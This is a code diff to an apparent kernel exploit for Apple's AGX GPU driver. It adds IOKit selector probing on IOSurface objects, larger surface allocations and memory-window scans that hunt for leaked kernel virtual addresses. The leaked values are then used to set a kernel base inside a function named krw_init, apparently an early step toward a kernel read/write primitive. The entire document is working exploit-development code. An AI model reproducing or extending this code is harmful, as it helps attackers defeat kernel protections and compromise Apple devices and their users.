@@ -130,6 +130,34 @@ static uint32_t create_surface(io_connect_t conn, NSString *xml, kern_return_t *
     return sid;
 }
 
+static void probe_surface_actions(io_connect_t conn, uint32_t sid) {
+    if (!conn || sid == 0) return;
+
+    const uint32_t selectors[] = { 1, 2, 3, 4 };
+    for (size_t idx = 0; idx < sizeof(selectors) / sizeof(selectors[0]); idx++) {
+        uint32_t sel = selectors[idx];
+        uint64_t inSc[2] = { (uint64_t)sid, 0 };
+        uint64_t outSc[4] = { 0 };
+        uint32_t outScCnt = 4;
+        uint8_t outSt[0x40] = { 0 };
+        size_t outStSz = sizeof(outSt);
+
+        kern_return_t kr = IOConnectCallMethod(conn, sel, inSc, 2,
+                                               &sid, sizeof(sid),
+                                               outSc, &outScCnt,
+                                               outSt, &outStSz);
+        uint64_t nonZeroSc = 0;
+        for (uint32_t k = 0; k < outScCnt; k++) {
+            if (outSc[k] != 0) nonZeroSc++;
+        }
+        if (kr != kIOReturnUnsupported && kr != kIOReturnBadArgument &&
+            (kr == KERN_SUCCESS || nonZeroSc > 0)) {
+            observer_log(@"ActionProbe sid=%u sel=%u kr=0x%x scCnt=%u nzSc=%llu sc0=0x%llx sc1=0x%llx stSz=0x%zx",
+                         sid, sel, kr, outScCnt, nonZeroSc, outSc[0], outSc[1], outStSz);
+        }
+    }
+}
+
 static io_service_t find_agx_service(const char **out_name) {
     const char *candidates[] = {
         "AGXAcceleratorG14",
@@ -366,6 +394,7 @@ int krw_init(void) {
     if (!gCtrlSid) {
         return KRW_ERR_SURFACE_CREATE;
     }
+    probe_surface_actions(gConn, gCtrlSid);
 
     gDev = MTLCreateSystemDefaultDevice();
     gQueue = [gDev newCommandQueue];
@@ -384,14 +413,13 @@ int krw_init(void) {
         int allocSz;
         int bpe;
         uint32_t pixFmt;
-        bool broadScan;
+        bool bigSurfaceScan;
     } p0_variant_t;
 
     const p0_variant_t variants[] = {
-        { "P0_base",       64,  64, 4, 256, 16384,  65536, 4, 1111970369U, false },
-        { "P0_wide_128",  128,  64, 4, 512, 32768, 131072, 4, 1111970369U, true  },
-        { "P0_tall_128",   64, 128, 4, 256, 32768, 131072, 4, 1111970369U, true  },
-        { "P0_rgba64_f",   64,  64, 4, 512, 32768, 131072, 8, 1380401751U, true  },
+        { "P0_base",     64,   64, 4, 256, 16384,  0x10000, 4, 1111970369U, false },
+        { "P0_big_512k", 64,   64, 4, 512, 65536,  0x80000, 4, 1111970369U, true  },
+        { "P0_big_1m",   128, 128, 4, 512, 65536, 0x100000, 4, 1111970369U, true  },
     };
 
     uint64_t observedKva = 0;
@@ -411,6 +439,7 @@ int krw_init(void) {
             observer_log(@"%s -> sid=0 kr=0x%x", variants[i].label, pKr);
             continue;
         }
+        probe_surface_actions(gConn, sid);
 
         IOSurfaceRef surf = IOSurfaceLookup(sid);
         if (!surf) {
@@ -440,40 +469,38 @@ int krw_init(void) {
         uint64_t span = 0;
         kern_return_t mapKr = KERN_FAILURE;
         uint64_t ga = agx_map_single(sid, &ac, &span, &mapKr);
-        observer_log(@"%s sid=%u (%dx%d sl=%d bpr=%d psz=%d alloc=0x%zx bpe=%d fmt=%u) -> ga=0x%llx span=0x%llx mapKr=0x%x",
+        observer_log(@"%s sid=%u (%dx%d sl=%d bpr=%d psz=%d alloc=0x%zx) -> ga=0x%llx span=0x%llx mapKr=0x%x",
                      variants[i].label, sid, variants[i].width, variants[i].height,
                      variants[i].slices, variants[i].bpr, variants[i].planeSz,
-                     alloc, variants[i].bpe, variants[i].pixFmt, ga, span, mapKr);
+                     alloc, ga, span, mapKr);
 
         if (ga != 0 && ac != 0) {
+            uint64_t surfKva = 0;
             char t18[32], t38[32];
             snprintf(t18, sizeof(t18), "%s:win18k", variants[i].label);
             snprintf(t38, sizeof(t38), "%s:win38k", variants[i].label);
 
-            scan_surface_window(buf, 0x18000, 0x180c0, 0x8, t18, ga, 12, &observedKva);
-            scan_surface_window(buf, 0x37fe0, 0x38040, 0x8, t38, ga, 12, &observedKva);
+            scan_surface_window(buf, 0x18000, 0x180c0, 0x8, t18, ga, 12, &surfKva);
+            scan_surface_window(buf, 0x37fe0, 0x38040, 0x8, t38, ga, 12, &surfKva);
 
-            if (variants[i].broadScan) {
-                char t0[32], t10[32], t20[32], tHi[32];
-                snprintf(t0, sizeof(t0), "%s:d0_1k", variants[i].label);
-                snprintf(t10, sizeof(t10), "%s:d10_20k", variants[i].label);
-                snprintf(t20, sizeof(t20), "%s:d20_38k", variants[i].label);
-                snprintf(tHi, sizeof(tHi), "%s:d38k_hi", variants[i].label);
-
+            if (variants[i].bigSurfaceScan) {
+                char tBig[32];
+                snprintf(tBig, sizeof(tBig), "%s:big38_hi", variants[i].label);
                 int64_t safeEnd = (int64_t)(alloc & ~0x7ULL);
-                scan_surface_window(buf, 0x00000, (safeEnd < 0x01000) ? safeEnd : 0x01000, 0x20, t0, ga, 16, &observedKva);
-                if (safeEnd > 0x10000) {
-                    int64_t end10 = (safeEnd < 0x20000) ? safeEnd : 0x20000;
-                    scan_surface_window(buf, 0x10000, end10, 0x100, t10, ga, 16, &observedKva);
+                int64_t endBig = (safeEnd < 0x100000) ? safeEnd : 0x100000;
+                if (endBig > 0x38040) {
+                    scan_surface_window(buf, 0x38040, endBig, 0x200, tBig, ga, 16, &surfKva);
                 }
-                if (safeEnd > 0x20000) {
-                    int64_t end20 = (safeEnd < 0x38000) ? safeEnd : 0x38000;
-                    scan_surface_window(buf, 0x20000, end20, 0x200, t20, ga, 16, &observedKva);
-                }
-                if (safeEnd > 0x38040) {
-                    int64_t endHi = (safeEnd < 0x80000) ? safeEnd : 0x80000;
-                    scan_surface_window(buf, 0x38040, endHi, 0x100, tHi, ga, 16, &observedKva);
-                }
+            }
+
+            if (surfKva != 0) {
+                char tFull[32];
+                snprintf(tFull, sizeof(tFull), "%s:cand_full", variants[i].label);
+                int64_t safeEnd = (int64_t)(alloc & ~0x7ULL);
+                int64_t endFull = (safeEnd < 0x100000) ? safeEnd : 0x100000;
+                observer_log(@"Aday çıktı (%s: 0x%llx); yüzey 0x0..0x%llx aralığı tam taranıyor.",
+                             variants[i].label, surfKva, (uint64_t)endFull);
+                scan_surface_window(buf, 0x00000, endFull, 0x40, tFull, ga, 32, &observedKva);
             }
 
             if (gSurf) CFRelease(gSurf);
@@ -486,9 +513,9 @@ int krw_init(void) {
             gAgxSpan = span;
             gAgxVa = ga;
 
-            if (verify_kernel_va_range(observedKva)) {
-                gKernelBase = observedKva;
-                gAgxVa = observedKva;
+            if (verify_kernel_va_range(surfKva) || verify_kernel_va_range(observedKva)) {
+                gKernelBase = verify_kernel_va_range(observedKva) ? observedKva : surfKva;
+                gAgxVa = gKernelBase;
                 return KRW_SUCCESS;
             }
         } else {
